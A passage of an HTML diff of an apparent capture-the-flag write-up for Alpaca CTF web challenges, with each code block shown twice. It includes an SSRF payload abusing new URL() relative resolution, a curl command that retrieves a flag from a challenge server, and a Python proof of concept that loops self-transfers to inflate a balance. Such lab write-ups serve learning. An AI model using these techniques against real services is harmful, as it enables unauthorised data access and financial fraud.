res.<span class="title function_">send</span>(err.<span class="property">message</span>);</span><br><span class="line">    &#125;</span><br><span class="line">  &#125;)</span><br><span class="line">  .<span class="title function_">listen</span>(<span class="number">3000</span>);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Waf function checks if the path is a <code>string</code>, it starts with <code>/</code> or includes <code>emoji</code>.It throws an error if it appears otherwise.-:</li>
 </ul>
-<pre><code class="language-js">const waf = (path) =&gt; {
-  if (typeof path !== &quot;string&quot;) throw new Error(&quot;Invalid types&quot;);
-  if (!path.startsWith(&quot;/&quot;)) throw new Error(&quot;Invalid 1&quot;);
-  if (!path.includes(&quot;emoji&quot;)) throw new Error(&quot;Invalid 2&quot;);
-  return path;
-};
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> <span class="title function_">waf</span> = (<span class="params">path</span>) =&gt; &#123;</span><br><span class="line">  <span class="keyword">if</span> (<span class="keyword">typeof</span> path !== <span class="string">&quot;string&quot;</span>) <span class="keyword">throw</span> <span class="keyword">new</span> <span class="title class_">Error</span>(<span class="string">&quot;Invalid types&quot;</span>);</span><br><span class="line">  <span class="keyword">if</span> (!path.<span class="title function_">startsWith</span>(<span class="string">&quot;/&quot;</span>)) <span class="keyword">throw</span> <span class="keyword">new</span> <span class="title class_">Error</span>(<span class="string">&quot;Invalid 1&quot;</span>);</span><br><span class="line">  <span class="keyword">if</span> (!path.<span class="title function_">includes</span>(<span class="string">&quot;emoji&quot;</span>)) <span class="keyword">throw</span> <span class="keyword">new</span> <span class="title class_">Error</span>(<span class="string">&quot;Invalid 2&quot;</span>);</span><br><span class="line">  <span class="keyword">return</span> path;</span><br><span class="line">&#125;;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The <code>/api/</code> route checks the query param which is passed to <code>new Url()</code> to form a path for <code>http://backend:3000</code> like <code>http://backend:3000/zzzz</code> if the path is <code>zzzz</code>.It passes to the <code>fetch()</code> to make a request.<code>Url()</code> is the vulnerable part but we'll get back to it later.</li>
 </ul>
-<pre><code class="language-js">express()
-  .get(&quot;/&quot;, (req, res) =&gt; res.type(&quot;html&quot;).send(fs.readFileSync(&quot;index.html&quot;)))
-  .get(&quot;/api&quot;, async (req, res) =&gt; {
-    try {
-      const path = waf(req.query.path);
-      const url = new URL(path, &quot;http://backend:3000&quot;);
-      const emoji = await fetch(url).then((r) =&gt; r.text());
-      res.send(emoji);
-    } catch (err) {
-      res.send(err.message);
-    }
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_">express</span>()</span><br><span class="line">  .<span class="title function_">get</span>(<span class="string">&quot;/&quot;</span>, <span class="function">(<span class="params">req, res</span>) =&gt;</span> res.<span class="title function_">type</span>(<span class="string">&quot;html&quot;</span>).<span class="title function_">send</span>(fs.<span class="title function_">readFileSync</span>(<span class="string">&quot;index.html&quot;</span>)))</span><br><span class="line">  .<span class="title function_">get</span>(<span class="string">&quot;/api&quot;</span>, <span class="title function_">async</span> (req, res) =&gt; &#123;</span><br><span class="line">    <span class="keyword">try</span> &#123;</span><br><span class="line">      <span class="keyword">const</span> path = <span class="title function_">waf</span>(req.<span class="property">query</span>.<span class="property">path</span>);</span><br><span class="line">      <span class="keyword">const</span> url = <span class="keyword">new</span> <span class="title function_">URL</span>(path, <span class="string">&quot;http://backend:3000&quot;</span>);</span><br><span class="line">      <span class="keyword">const</span> emoji = <span class="keyword">await</span> <span class="title function_">fetch</span>(url).<span class="title function_">then</span>(<span class="function">(<span class="params">r</span>) =&gt;</span> r.<span class="title function_">text</span>());</span><br><span class="line">      res.<span class="title function_">send</span>(emoji);</span><br><span class="line">    &#125; <span class="keyword">catch</span> (err) &#123;</span><br><span class="line">      res.<span class="title function_">send</span>(err.<span class="property">message</span>);</span><br><span class="line">    &#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Backtend code does nothing but sends an emoji-:</li>
 </ul>
-<pre><code class="language-js">import express from &quot;express&quot;;
-import * as emoji from &quot;node-emoji&quot;;
-
-express()
-  .get(&quot;/emoji/:text&quot;, (req, res) =&gt;
-    res.send(emoji.get(req.params.text) ?? &quot;❓&quot;)
-  )
-  .listen(3000);
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> express <span class="keyword">from</span> <span class="string">&quot;express&quot;</span>;</span><br><span class="line"><span class="keyword">import</span> * <span class="keyword">as</span> emoji <span class="keyword">from</span> <span class="string">&quot;node-emoji&quot;</span>;</span><br><span class="line"></span><br><span class="line"><span class="title function_">express</span>()</span><br><span class="line">  .<span class="title function_">get</span>(<span class="string">&quot;/emoji/:text&quot;</span>, <span class="function">(<span class="params">req, res</span>) =&gt;</span></span><br><span class="line">    res.<span class="title function_">send</span>(emoji.<span class="title function_">get</span>(req.<span class="property">params</span>.<span class="property">text</span>) ?? <span class="string">&quot;❓&quot;</span>)</span><br><span class="line">  )</span><br><span class="line">  .<span class="title function_">listen</span>(<span class="number">3000</span>);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Last backend url is <code>secret:1337</code>.Code-:</li>
 </ul>
-<pre><code class="language-js">import express from &quot;express&quot;;
-
-const FLAG = process.env.FLAG ?? &quot;Alpaca{REDACTED}&quot;;
-
-express()
-  // http://secret:1337/flag
-  .get(&quot;/flag&quot;, (req, res) =&gt; res.send(FLAG))
-  .listen(1337);
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> express <span class="keyword">from</span> <span class="string">&quot;express&quot;</span>;</span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> <span class="variable constant_">FLAG</span> = process.<span class="property">env</span>.<span class="property">FLAG</span> ?? <span class="string">&quot;Alpaca&#123;REDACTED&#125;&quot;</span>;</span><br><span class="line"></span><br><span class="line"><span class="title function_">express</span>()</span><br><span class="line">  <span class="comment">// http://secret:1337/flag</span></span><br><span class="line">  .<span class="title function_">get</span>(<span class="string">&quot;/flag&quot;</span>, <span class="function">(<span class="params">req, res</span>) =&gt;</span> res.<span class="title function_">send</span>(<span class="variable constant_">FLAG</span>))</span><br><span class="line">  .<span class="title function_">listen</span>(<span class="number">1337</span>);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The route <code>/flag</code> returns the flag.</li>
 <li>I checked <a target="_blank" rel="noopener" href="https://developer.mozilla.org/en-US/docs/Web/API/URL">MDN-Web Apis</a> for important info on Url(). If a relative url like <code>//secret:1337/flag</code> is passed as the first argument, it is picked over the absolute url as seen here.We can exploit this quirk to read this flag.</li>
 </ul>
-<pre><code class="language-js">new URL(&quot;//foo.example&quot;, &quot;https://example.com&quot;);
-// =&gt; 'https://foo.example/' (see relative URLs)
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">new</span> <span class="title function_">URL</span>(<span class="string">&quot;//foo.example&quot;</span>, <span class="string">&quot;https://example.com&quot;</span>);</span><br><span class="line"><span class="comment">// =&gt; &#x27;https://foo.example/&#x27; (see relative URLs)</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Exploitng it</li>
 </ul>
-<pre><code class="language-js">&quot;//secret:1337/flag?emoji&quot;//I passed emoji as a query since it is required
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="string">&quot;//secret:1337/flag?emoji&quot;</span><span class="comment">//I passed emoji as a query since it is required</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Using curl-:</li>
 </ul>
-<pre><code class="language-bash">curl http://34.170.146.252:5737/api\?path\=//secret:1337/flag\?emoji                                                                                                              
-Alpaca{Sup3r_Speci4l_Rar3_Flag}%
-</code></pre>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl http://34.170.146.252:5737/api\?path\=//secret:1337/flag\?emoji                                                                                                              </span><br><span class="line">Alpaca&#123;Sup3r_Speci4l_Rar3_Flag&#125;%</span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="alpaca-bank">Alpaca Bank</h3>
-<hr>
-<img width="818" height="499" alt="image" src="https://github.com/user-attachments/assets/be871ce6-0f9a-4c32-b21b-17ecf43169e5" />
+<h3 id="alpaca-bank"><a href="#alpaca-bank" class="headerlink" title="alpaca-bank"></a>Alpaca Bank</h3>
+<hr class='item-img' data-src='https://github.com/user-attachments/assets/be871ce6-0f9a-4c32-b21b-17ecf43169e5'><img width="818" height="499" alt="image" src="https://github.com/user-attachments/assets/be871ce6-0f9a-4c32-b21b-17ecf43169e5" />
 <hr>
 <ul>
 <li>Code-:</li>
 </ul>
-<pre><code class="language-js">const express = require('express');
-const crypto = require('crypto');
-const path = require('path');
-const app = express();
-
-const FLAG = process.env.FLAG ?? &quot;Alpaca{**** REDACTED ****}&quot;;
-const TRILLION = 1_000_000_000_000;
-
-app.use(express.json());
-
-const users = new Set();
-const balances = new Map();
-
-app.post('/api/register', (req, res) =&gt; {
-    const id = crypto.randomBytes(10).toString('hex');
-    users.add(id);
-    balances.set(id, 10); // Initial balance
-    res.status(201).json({ user: id });
-});
-
-app.get('/api/user/:user', (req, res) =&gt; {
-    const user = req.params.user;
-    if (!users.has(user)) return res.status(404).send({ error: 'User not found' });
-    res.status(200).json({
-        user: user,
-        balance: balances.get(user),
-        flag: balances.get(user) &gt;= TRILLION ? FLAG : null // 🚩
-    });
-});
-
-app.post('/api/transfer', (req, res) =&gt; {
-    const { fromUser, toUser, amount } = req.body;
-
-    if (!Number.isInteger(amount) || amount &lt;= 0) {
-        return res.status(400).send({ error: 'Invalid amount' });
-    }
-    if (!users.has(fromUser) || !users.has(toUser)) {
-        return res.status(400).send({ error: 'Invalid user ID' });
-    }
-
-    const fromBalance = balances.get(fromUser);
-    const toBalance = balances.get(toUser);
-    if (fromBalance &lt; amount) {
-        return res.status(400).send({ error: 'Insufficient funds' });
-    }
-    
-    balances.set(fromUser, fromBalance - amount);
-    balances.set(toUser, toBalance + amount);
-
-    res.status(200).json({
-        receipt: `${fromUser} -&gt; ${toUser} (${amount} yen)`
-    });
-});
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> express = <span class="built_in">require</span>(<span class="string">&#x27;express&#x27;</span>);</span><br><span class="line"><span class="keyword">const</span> crypto = <span class="built_in">require</span>(<span class="string">&#x27;crypto&#x27;</span>);</span><br><span class="line"><span class="keyword">const</span> path = <span class="built_in">require</span>(<span class="string">&#x27;path&#x27;</span>);</span><br><span class="line"><span class="keyword">const</span> app = <span class="title function_">express</span>();</span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> <span class="variable constant_">FLAG</span> = process.<span class="property">env</span>.<span class="property">FLAG</span> ?? <span class="string">&quot;Alpaca&#123;**** REDACTED ****&#125;&quot;</span>;</span><br><span class="line"><span class="keyword">const</span> <span class="variable constant_">TRILLION</span> = <span class="number">1_000_000_000_000</span>;</span><br><span class="line"></span><br><span class="line">app.<span class="title function_">use</span>(express.<span class="title function_">json</span>());</span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> users = <span class="keyword">new</span> <span class="title class_">Set</span>();</span><br><span class="line"><span class="keyword">const</span> balances = <span class="keyword">new</span> <span class="title class_">Map</span>();</span><br><span class="line"></span><br><span class="line">app.<span class="title function_">post</span>(<span class="string">&#x27;/api/register&#x27;</span>, <span class="function">(<span class="params">req, res</span>) =&gt;</span> &#123;</span><br><span class="line">    <span class="keyword">const</span> id = crypto.<span class="title function_">randomBytes</span>(<span class="number">10</span>).<span class="title function_">toString</span>(<span class="string">&#x27;hex&#x27;</span>);</span><br><span class="line">    users.<span class="title function_">add</span>(id);</span><br><span class="line">    balances.<span class="title function_">set</span>(id, <span class="number">10</span>); <span class="comment">// Initial balance</span></span><br><span class="line">    res.<span class="title function_">status</span>(<span class="number">201</span>).<span class="title function_">json</span>(&#123; <span class="attr">user</span>: id &#125;);</span><br><span class="line">&#125;);</span><br><span class="line"></span><br><span class="line">app.<span class="title function_">get</span>(<span class="string">&#x27;/api/user/:user&#x27;</span>, <span class="function">(<span class="params">req, res</span>) =&gt;</span> &#123;</span><br><span class="line">    <span class="keyword">const</span> user = req.<span class="property">params</span>.<span class="property">user</span>;</span><br><span class="line">    <span class="keyword">if</span> (!users.<span class="title function_">has</span>(user)) <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">404</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;User not found&#x27;</span> &#125;);</span><br><span class="line">    res.<span class="title function_">status</span>(<span class="number">200</span>).<span class="title function_">json</span>(&#123;</span><br><span class="line">        <span class="attr">user</span>: user,</span><br><span class="line">        <span class="attr">balance</span>: balances.<span class="title function_">get</span>(user),</span><br><span class="line">        <span class="attr">flag</span>: balances.<span class="title function_">get</span>(user) &gt;= <span class="variable constant_">TRILLION</span> ? <span class="variable constant_">FLAG</span> : <span class="literal">null</span> <span class="comment">// 🚩</span></span><br><span class="line">    &#125;);</span><br><span class="line">&#125;);</span><br><span class="line"></span><br><span class="line">app.<span class="title function_">post</span>(<span class="string">&#x27;/api/transfer&#x27;</span>, <span class="function">(<span class="params">req, res</span>) =&gt;</span> &#123;</span><br><span class="line">    <span class="keyword">const</span> &#123; fromUser, toUser, amount &#125; = req.<span class="property">body</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (!<span class="title class_">Number</span>.<span class="title function_">isInteger</span>(amount) || amount &lt;= <span class="number">0</span>) &#123;</span><br><span class="line">        <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Invalid amount&#x27;</span> &#125;);</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="keyword">if</span> (!users.<span class="title function_">has</span>(fromUser) || !users.<span class="title function_">has</span>(toUser)) &#123;</span><br><span class="line">        <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Invalid user ID&#x27;</span> &#125;);</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">const</span> fromBalance = balances.<span class="title function_">get</span>(fromUser);</span><br><span class="line">    <span class="keyword">const</span> toBalance = balances.<span class="title function_">get</span>(toUser);</span><br><span class="line">    <span class="keyword">if</span> (fromBalance &lt; amount) &#123;</span><br><span class="line">        <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Insufficient funds&#x27;</span> &#125;);</span><br><span class="line">    &#125;</span><br><span class="line">    </span><br><span class="line">    balances.<span class="title function_">set</span>(fromUser, fromBalance - amount);</span><br><span class="line">    balances.<span class="title function_">set</span>(toUser, toBalance + amount);</span><br><span class="line"></span><br><span class="line">    res.<span class="title function_">status</span>(<span class="number">200</span>).<span class="title function_">json</span>(&#123;</span><br><span class="line">        <span class="attr">receipt</span>: <span class="string">`<span class="subst">$&#123;fromUser&#125;</span> -&gt; <span class="subst">$&#123;toUser&#125;</span> (<span class="subst">$&#123;amount&#125;</span> yen)`</span></span><br><span class="line">    &#125;);</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Vulnerable route is <code>/api/transfer</code>-:</li>
 </ul>
-<pre><code class="language-js">app.post('/api/transfer', (req, res) =&gt; {
-    const { fromUser, toUser, amount } = req.body;
-
-    if (!Number.isInteger(amount) || amount &lt;= 0) {
-        return res.status(400).send({ error: 'Invalid amount' });
-    }
-    if (!users.has(fromUser) || !users.has(toUser)) {
-        return res.status(400).send({ error: 'Invalid user ID' });
-    }
-
-    const fromBalance = balances.get(fromUser);
-    const toBalance = balances.get(toUser);
-    if (fromBalance &lt; amount) {
-        return res.status(400).send({ error: 'Insufficient funds' });
-    }
-    
-    balances.set(fromUser, fromBalance - amount);
-    balances.set(toUser, toBalance + amount);
-
-    res.status(200).json({
-        receipt: `${fromUser} -&gt; ${toUser} (${amount} yen)`
-    });
-});
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line">app.<span class="title function_">post</span>(<span class="string">&#x27;/api/transfer&#x27;</span>, <span class="function">(<span class="params">req, res</span>) =&gt;</span> &#123;</span><br><span class="line">    <span class="keyword">const</span> &#123; fromUser, toUser, amount &#125; = req.<span class="property">body</span>;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (!<span class="title class_">Number</span>.<span class="title function_">isInteger</span>(amount) || amount &lt;= <span class="number">0</span>) &#123;</span><br><span class="line">        <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Invalid amount&#x27;</span> &#125;);</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="keyword">if</span> (!users.<span class="title function_">has</span>(fromUser) || !users.<span class="title function_">has</span>(toUser)) &#123;</span><br><span class="line">        <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Invalid user ID&#x27;</span> &#125;);</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">const</span> fromBalance = balances.<span class="title function_">get</span>(fromUser);</span><br><span class="line">    <span class="keyword">const</span> toBalance = balances.<span class="title function_">get</span>(toUser);</span><br><span class="line">    <span class="keyword">if</span> (fromBalance &lt; amount) &#123;</span><br><span class="line">        <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Insufficient funds&#x27;</span> &#125;);</span><br><span class="line">    &#125;</span><br><span class="line">    </span><br><span class="line">    balances.<span class="title function_">set</span>(fromUser, fromBalance - amount);</span><br><span class="line">    balances.<span class="title function_">set</span>(toUser, toBalance + amount);</span><br><span class="line"></span><br><span class="line">    res.<span class="title function_">status</span>(<span class="number">200</span>).<span class="title function_">json</span>(&#123;</span><br><span class="line">        <span class="attr">receipt</span>: <span class="string">`<span class="subst">$&#123;fromUser&#125;</span> -&gt; <span class="subst">$&#123;toUser&#125;</span> (<span class="subst">$&#123;amount&#125;</span> yen)`</span></span><br><span class="line">    &#125;);</span><br><span class="line">&#125;);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Although, the code allows strict check for the amount passed to avoid negative figures or data types.</li>
 </ul>
-<pre><code class="language-js"> const { fromUser, toUser, amount } = req.body;
-
-    if (!Number.isInteger(amount) || amount &lt;= 0) {
-        return res.status(400).send({ error: 'Invalid amount' });
-    }
-    if (!users.has(fromUser) || !users.has(toUser)) {
-        return res.status(400).send({ error: 'Invalid user ID' });
-    }
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> &#123; fromUser, toUser, amount &#125; = req.<span class="property">body</span>;</span><br><span class="line"></span><br><span class="line">   <span class="keyword">if</span> (!<span class="title class_">Number</span>.<span class="title function_">isInteger</span>(amount) || amount &lt;= <span class="number">0</span>) &#123;</span><br><span class="line">       <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Invalid amount&#x27;</span> &#125;);</span><br><span class="line">   &#125;</span><br><span class="line">   <span class="keyword">if</span> (!users.<span class="title function_">has</span>(fromUser) || !users.<span class="title function_">has</span>(toUser)) &#123;</span><br><span class="line">       <span class="keyword">return</span> res.<span class="title function_">status</span>(<span class="number">400</span>).<span class="title function_">send</span>(&#123; <span class="attr">error</span>: <span class="string">&#x27;Invalid user ID&#x27;</span> &#125;);</span><br><span class="line">   &#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>But, it doesn't restrict self-transfer for ids.Also, in the implementation of <code>fromBalance</code> and <code>toBalance</code>, if a user send an amount equals to his balance, it deducts it from the actual balance which will be the <code>10</code> and also adds it back to the same balance since it is the same balance which is like double additon of the amount.A trillion is required to buy the flag, we can do this repeatedly and increasing the amount to get the flag.</li>
 </ul>
-<pre><code class="language-js">balances.set(fromUser, fromBalance - amount);
-    balances.set(toUser, toBalance + amount);
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">balances.<span class="title function_">set</span>(fromUser, fromBalance - amount);</span><br><span class="line">    balances.<span class="title function_">set</span>(toUser, toBalance + amount);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Proof-of-concept-:</li>
 </ul>
-<pre><code class="language-python3">#! /usr/bin/env python3
-import requests
-import asyncio
-
-url = &quot;http://34.170.146.252:48620&quot;
-user_id = requests.post(url + &quot;/api/register&quot;).json()[&quot;user&quot;]
-
-async def check_balance(user_id: str) -&gt; int:
-    data = requests.get(url+&quot;/api/user/&quot;+user_id).json()
-    print(data)
-    if  data[&quot;flag&quot;] != None:
-        print(data[&quot;flag&quot;])
-        exit()
-    return data[&quot;balance&quot;]
-async def main():
-    while True: 
-      balance = await check_balance(user_id)
-      data = {&quot;fromUser&quot;:user_id,&quot;toUser&quot;:user_id,&quot;amount&quot;: balance}
-      headers =  {&quot;Content-Type&quot;:&quot;application/json&quot;}
-      requests.post(url+&quot;/api/transfer&quot;,json=data)
-
-if __name__ == &quot;__main__&quot;:
-    asyncio.run(main())
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line">#! /usr/bin/env python3</span><br><span class="line">import requests</span><br><span class="line">import asyncio</span><br><span class="line"></span><br><span class="line">url = &quot;http://34.170.146.252:48620&quot;</span><br><span class="line">user_id = requests.post(url + &quot;/api/register&quot;).json()[&quot;user&quot;]</span><br><span class="line"></span><br><span class="line">async def check_balance(user_id: str) -&gt; int:</span><br><span class="line">    data = requests.get(url+&quot;/api/user/&quot;+user_id).json()</span><br><span class="line">    print(data)</span><br><span class="line">    if  data[&quot;flag&quot;] != None:</span><br><span class="line">        print(data[&quot;flag&quot;])</span><br><span class="line">        exit()</span><br><span class="line">    return data[&quot;balance&quot;]</span><br><span class="line">async def main():</span><br><span class="line">    while True: </span><br><span class="line">      balance = await check_balance(user_id)</span><br><span class="line">      data = &#123;&quot;fromUser&quot;:user_id,&quot;toUser&quot;:user_id,&quot;amount&quot;: balance&#125;</span><br><span class="line">      headers =  &#123;&quot;Content-Type&quot;:&quot;application/json&quot;&#125;</span><br><span class="line">      requests.post(url+&quot;/api/transfer&quot;,json=data)</span><br><span class="line"></span><br><span class="line">if __name__ == &quot;__main__&quot;:</span><br><span class="line">    asyncio.run(main())</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Flag-:<code>Alpaca{this_weekend_is_SECCON_CTF_14_Quals_dont_miss_it}</code></li>
-</ul>
-<img width="1597" height="790" alt="image" src="https://github.com/user-attachments/assets/5e190596-0320-4593-9264-6e764c76a85d" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/5e190596-0320-4593-9264-6e764c76a85d'><img width="1597" height="790" alt="image" src="https://github.com/user-attachments/assets/5e190596-0320-4593-9264-6e764c76a85d" />
 <hr>
-<h3 id="cat">Cat</h3>
-<hr>
-<img width="838" height="376" alt="image" src="https://github.com/user-attachments/assets/49154e38-3b1d-44b3-8828-1c83d838a368" />
+<h3 id="cat"><a href="#cat" class="headerlink" title="cat"></a>Cat</h3>
+<hr class='item-img' data-src='https://github.com/user-attachments/assets/49154e38-3b1d-44b3-8828-1c83d838a368'><img width="838" height="376" alt="image" src="https://github.com/user-attachments/assets/49154e38-3b1d-44b3-8828-1c83d838a368" />
 <hr>
 <ul>
 <li><code>App.py</code>-:</li>
 </ul>
-<pre><code class="language-python3">@app.get(&quot;/cat&quot;)
-def cat():
-    file = request.args.get(&quot;file&quot;, &quot;app.py&quot;)
-    if not Path(file).exists():
-        return &quot;🚫&quot;
-    if &quot;flag&quot; in file:
-        return &quot;🚩&quot;
-
-    return subprocess.run(
-        [&quot;cat&quot;, file],
-        capture_output=True,
-        timeout=1,
-        stdin=open(&quot;flag.txt&quot;),  # !!
-    ).stdout.decode()
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">@app.get(&quot;/cat&quot;)</span><br><span class="line">def cat():</span><br><span class="line">    file = request.args.get(&quot;file&quot;, &quot;app.py&quot;)</span><br><span class="line">    if not Path(file).exists():</span><br><span class="line">        return &quot;🚫&quot;</span><br><span class="line">    if &quot;flag&quot; in file:</span><br><span class="line">        return &quot;🚩&quot;</span><br><span class="line"></span><br><span class="line">    return subprocess.run(</span><br><span class="line">        [&quot;cat&quot;, file],</span><br><span class="line">        capture_output=True,</span><br><span class="line">        timeout=1,</span><br><span class="line">        stdin=open(&quot;flag.txt&quot;),  # !!</span><br><span class="line">    ).stdout.decode()</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The code receives the <code>file</code> parameter and passes it to <code>Path(file).exist()</code> to check if it exists and also if the word <code>flag</code> is in it.</li>
 </ul>
-<pre><code class="language-python3">file = request.args.get(&quot;file&quot;, &quot;app.py&quot;)
-    if not Path(file).exists():
-        return &quot;🚫&quot;
-    if &quot;flag&quot; in file:
-        return &quot;🚩&quot;
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">file = request.args.get(&quot;file&quot;, &quot;app.py&quot;)</span><br><span class="line">    if not Path(file).exists():</span><br><span class="line">        return &quot;🚫&quot;</span><br><span class="line">    if &quot;flag&quot; in file:</span><br><span class="line">        return &quot;🚩&quot;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>It passes the file to <code>cat</code> to read the file.Also, it reads <code>flag.txt</code> with open and passes to stdin.</li>
 </ul>
